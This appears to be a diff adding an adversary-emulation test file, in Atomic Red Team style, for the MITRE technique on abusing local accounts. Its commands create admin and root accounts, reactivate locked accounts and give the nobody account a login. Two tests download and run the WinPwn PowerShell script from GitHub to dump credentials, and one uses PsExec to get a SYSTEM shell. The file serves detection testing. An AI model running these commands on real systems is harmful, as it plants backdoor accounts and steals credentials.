@@ -1,0 +1,85 @@
+{
+  "ID": "T1078.003",
+  "Title": "Valid Accounts: Local Accounts",
+  "Description": "Adversaries create, enable, reactivate, or repurpose local accounts (or escalate existing ones) on Windows, macOS, Linux, and BSD systems to obtain persistent or privileged access while appearing as legitimate users.",
+  "atomic_tests": [
+    {
+      "title": "Create local account with admin privileges",
+      "auto_generated_guid": "a524ce99-86de-4db6-b4f9-e08f35a47a15",
+      "description": "Creates a new local Windows user and adds it to the Administrators group.",
+      "command": "net user art-test /add\nnet user art-test #{password}\nnet localgroup administrators art-test /add"
+    },
+    {
+      "title": "Create local account with admin privileges - MacOS",
+      "auto_generated_guid": "f1275566-1c26-4b66-83e3-7f9f7f964daa",
+      "description": "Uses dscl to create a new macOS user account and adds it to the admin group.",
+      "command": "dscl . -create /Users/AtomicUser\ndscl . -create /Users/AtomicUser UserShell /bin/bash\ndscl . -create /Users/AtomicUser RealName \"Atomic User\"\ndscl . -create /Users/AtomicUser UniqueID 503\ndscl . -create /Users/AtomicUser PrimaryGroupID 503\ndscl . -create /Users/AtomicUser NFSHomeDirectory /Local/Users/AtomicUser\ndscl . -passwd /Users/AtomicUser mySecretPassword\ndscl . -append /Groups/admin GroupMembership AtomicUser"
+    },
+    {
+      "title": "Create local account with admin privileges using sysadminctl utility - MacOS",
+      "auto_generated_guid": "191db57d-091a-47d5-99f3-97fde53de505",
+      "description": "Uses the sysadminctl utility to create a new admin user on macOS.",
+      "command": "sysadminctl interactive -addUser art-tester -fullName ARTUser -password !pass123! -admin"
+    },
+    {
+      "title": "Enable root account using dsenableroot utility - MacOS",
+      "auto_generated_guid": "20b40ea9-0e17-4155-b8e6-244911a678ac",
+      "description": "Uses dsenableroot to enable the root account for the current or a new user on macOS.",
+      "command": "dsenableroot #current user\ndsenableroot -u art-tester -p art-tester -r art-root #new user"
+    },
+    {
+      "title": "Add a new/existing user to the admin group using dseditgroup utility - macOS",
+      "auto_generated_guid": "433842ba-e796-4fd5-a14f-95d3a1970875",
+      "description": "Uses dseditgroup to add a user to the admin group on macOS.",
+      "command": "dseditgroup -o edit -a art-user -t user admin"
+    },
+    {
+      "title": "WinPwn - Loot local Credentials - powerhell kittie ",
+      "auto_generated_guid": "9e9fd066-453d-442f-88c1-ad7911d32912",
+      "description": "Downloads and runs WinPwn to dump local credentials via the powerhell kittie function.",
+      "command": "iex(new-object net.webclient).downloadstring('https://raw.githubusercontent.com/S3cur3Th1sSh1t/WinPwn/121dcee26a7aca368821563cbe92b2b5638c5773/WinPwn.ps1')\nobfuskittiedump -consoleoutput -noninteractive"
+    },
+    {
+      "title": "WinPwn - Loot local Credentials - Safetykatz",
+      "auto_generated_guid": "e9fdb899-a980-4ba4-934b-486ad22e22f4",
+      "description": "Downloads and runs WinPwn to dump local credentials via the Safetykatz function.",
+      "command": "iex(new-object net.webclient).downloadstring('https://raw.githubusercontent.com/S3cur3Th1sSh1t/WinPwn/121dcee26a7aca368821563cbe92b2b5638c5773/WinPwn.ps1')\nsafedump -consoleoutput -noninteractive"
+    },
+    {
+      "title": "Create local account (Linux)",
+      "auto_generated_guid": "02a91c34-8a5b-4bed-87af-501103eb5357",
+      "description": "Creates a local Linux/BSD user named art, switches to it to run whoami, then exits.",
+      "command": "password=$(openssl passwd -1 art)\n([ \"$(uname)\" = 'Linux' ] && useradd --shell /bin/bash --create-home --password $password art) || (pw useradd art -g wheel -s /bin/sh && (echo $password | pw mod user testuser1 -h 0))\nsu art -c \"whoami; exit\"\n"
+    },
+    {
+      "title": "Reactivate a locked/expired account (Linux)",
+      "auto_generated_guid": "d2b95631-62d7-45a3-aaef-0972cea97931",
+      "description": "Creates, locks and expires a Linux account, then unlocks and renews it before logging in as that user.",
+      "command": "useradd --shell /bin/bash --create-home --password $(openssl passwd -1 art) art\nusermod --lock art\nusermod --expiredate \"1\" art\nusermod --unlock art\nusermod --expiredate \"99999\" art\nsu -c whoami art\n"
+    },
+    {
+      "title": "Reactivate a locked/expired account (FreeBSD)",
+      "auto_generated_guid": "09e3380a-fae5-4255-8b19-9950be0252cf",
+      "description": "Creates, locks and expires a FreeBSD account, then unlocks and renews it before logging in as that user.",
+      "command": "pw useradd art -g wheel -s /bin/sh\necho $(openssl passwd -1 art) | pw mod user testuser1 -h 0\npw lock art\npw usermod art -e +1d\npw unlock art\npw user mod art -e +99d\nsu art\nwhoami\nexit\n"
+    },
+    {
+      "title": "Login as nobody (Linux)",
+      "auto_generated_guid": "3d2cd093-ee05-41bd-a802-59ee5c301b85",
+      "description": "Changes the nobody account's shell and password on Linux, then logs in as nobody.",
+      "command": "cat /etc/passwd |grep nobody\nchsh --shell /bin/bash nobody\nusermod --password $(openssl passwd -1 nobody) nobody\nsu -c \"whoami\" nobody\n"
+    },
+    {
+      "title": "Login as nobody (freebsd)",
+      "auto_generated_guid": "16f6374f-7600-459a-9b16-6a88fd96d310",
+      "description": "Changes the nobody account's shell and password on FreeBSD, then logs in as nobody.",
+      "command": "cat /etc/passwd |grep nobody\npw usermod nobody -s /bin/sh\necho $(openssl passwd -1 art) | pw mod user nobody -h 0\nsu nobody\nwhoami\nexit\n"
+    },
+    {
+      "title": "Use PsExec to elevate to NT Authority\\SYSTEM account",
+      "auto_generated_guid": "6904235f-0f55-4039-8aed-41c300ff7733",
+      "description": "Uses PsExec to spawn a command prompt running as the local SYSTEM account.",
+      "command": "\"PathToAtomicsFolder\\..\\ExternalPayloads\\PsExec.exe\" -accepteula -s %COMSPEC% /c whoami\n"
+    }
+  ]
+}
